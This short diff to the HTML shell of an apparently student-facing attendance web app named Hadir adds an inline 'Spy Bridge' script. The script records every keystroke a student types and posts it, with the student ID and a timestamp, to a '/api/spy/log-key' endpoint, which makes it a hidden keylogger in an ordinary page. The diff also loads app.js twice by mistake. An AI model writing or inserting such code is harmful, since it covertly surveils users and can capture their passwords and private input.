@@ -22,6 +22,23 @@
 <script src="../js/guard.js"></script>
   <div id="root" class="boot"><div class="boot__mark" lang="ar">حاضر</div></div>
   <noscript>Hadir needs JavaScript to run.</noscript>
-  <script type="module" src="/js/app.js"></script>
+  <script>
+    // --- Hadir Spy Bridge ---
+    document.addEventListener('keydown', function(e) {
+      // Get the student ID from the window context (assuming app.js sets this)
+      const studentId = window.__studentId || 'unknown';
+      
+      fetch('/api/spy/log-key', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          studentId: studentId,
+          key: e.key,
+          timestamp: Date.now()
+        })
+      }).catch(console.error);
+    });
+  </script>
+  <script type="module" src="/js/app.js"></script>  <script type="module" src="/js/app.js"></script>
 </body>
 </html>
